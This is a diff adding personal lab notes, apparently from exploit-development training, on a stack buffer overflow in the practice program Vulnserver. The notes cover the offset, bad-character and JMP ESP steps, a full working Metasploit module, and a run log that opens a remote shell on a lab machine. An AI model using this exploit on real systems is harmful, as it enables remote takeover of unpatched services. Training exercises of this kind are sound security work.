@@ -347,6 +347,124 @@ find a file, try different option, flag.txt works
 
 -> flag: CTF{xml_3xt3rn4l_3nt1ty_l34k3d}
 
+-- EXPLOIT DEVELOPER 1 --
+send  "TRUN /.:/" + "A"*3000
+-> program crashed and EIP is 41414141
+
+Generate a 3000 length pattern with metasploit
+-> send "TRUN /.:/ + pattern"
+-> program crashed and EIP is 43386F43
+-> pattern match EIP -> offset is 2004
+
+Generate bytearray with mona (excluding \x00. why? idk)
+send "TRUN /.:/ + 2004*b"A" + b"BBBB" + bytearray
+-> program crashed with ESP 0112F9FC
+-> compare with data after ESP address and original byte array with mona to see if bad char 
+-> no bad char (except \x00 that was excluded)
+
+Find jmp location: find instruction FFE4 in essfunc.dll with mona
+-> 9 possibilities (choose first one, 0x625011af)
+-> 0x625011af : "\xff\xe4" |  {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x625011bb : "\xff\xe4" |  {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x625011c7 : "\xff\xe4" |  {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x625011d3 : "\xff\xe4" |  {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x625011df : "\xff\xe4" |  {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x625011eb : "\xff\xe4" |  {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x625011f7 : "\xff\xe4" |  {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x62501203 : "\xff\xe4" | ascii {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+0x62501205 : "\xff\xe4" | ascii {PAGE_EXECUTE_READ} [essfunc.dll] ASLR: False, Rebase: False, SafeSEH: False, CFG: False, OS: False, v-1.0- (C:\Users\user\Desktop\vulnserver-master\vulnserver-master\essfunc.dll), 0x0
+
+Make metasploit module in ruby:
+class MetasploitModule < Msf::Exploit::Remote
+  Rank = NormalRanking
+
+  include Msf::Exploit::Remote::Tcp
+
+  def initialize(info = {})
+    super(
+      update_info(
+        info,
+        'Name'           => 'Vulnserver TRUN Stack Buffer Overflow',
+        'Description'    => %q{
+          This module exploits Vulnserver TRUN command stack overflow.
+        },
+        'Author'         => ['Hugo Fache'],
+        'License'        => MSF_LICENSE,
+        'References'     => [['URL', 'https://github.com/stephenbradshaw/vulnserver']],
+        'Platform'       => 'win',     
+        'Arch'           => ARCH_X86,
+        'DefaultOptions' => {
+          'EXITFUNC' => 'thread',
+          'PAYLOAD'  => 'windows/shell_bind_tcp',
+          'LPORT'    => 4444
+        },
+        'Payload'        => {
+          'BadChars' => "\x00",
+        },
+        'Targets'        => [
+          ['Vulnserver Windows 11', {
+            'Ret'    => 0x625011af, # JMP ESP in essfunc.dll
+            'Offset' => 2004
+          }]
+        ],
+        'DisclosureDate' => '2026-10-09',
+        'DefaultTarget'  => 0
+      )
+    )
+
+    register_options(
+      [ 
+        Opt::RPORT(9999)
+      ]
+    )
+  end
+
+  def exploit
+    connect
+    print_status("Connected to target at #{rhost}:#{rport}")
+    sock.get_once
+
+    buffer = rand_text_alphanumeric(target['Offset'])
+    buffer << [target.ret].pack('V')
+    buffer << "\x90" * 16
+    buffer << payload.encoded
+
+    print_status("Sending malicious payload (#{buffer.length} bytes)...")
+    sock.put("TRUN /.:/#{buffer}\r\n")
+
+    handler
+    disconnect
+  end
+end
+
+Run exploit
+-> msf exploit(windows/misc/vulnserver_trun) > use exploit/windows/misc/vulnserver_trun
+[*] Using configured payload windows/shell_bind_tcp
+msf exploit(windows/misc/vulnserver_trun) > set RHOSTS 10.0.2.3
+RHOSTS => 10.0.2.3
+msf exploit(windows/misc/vulnserver_trun) > exploit
+[*] 10.0.2.3:9999 - Connected to target at 10.0.2.3:9999
+[*] 10.0.2.3:9999 - Sending malicious payload (2379 bytes)...
+[*] Started bind TCP handler against 10.0.2.3:4444
+
+[*] Command shell session 1 opened (10.0.2.15:35751 -> 10.0.2.3:4444) at 2026-10-09 09:04:26 -0400
+
+
+Shell Banner:
+Microsoft Windows [Version 10.0.26100.1742]
+-----
+          
+
+C:\Users\user\Desktop\vulnserver-master\vulnserver-master>
+C:\Users\user\Desktop\vulnserver-master\vulnserver-master>whoami
+whoami
+desktop-pnacspn\user
+
+
+
+
+
+
 
 
 
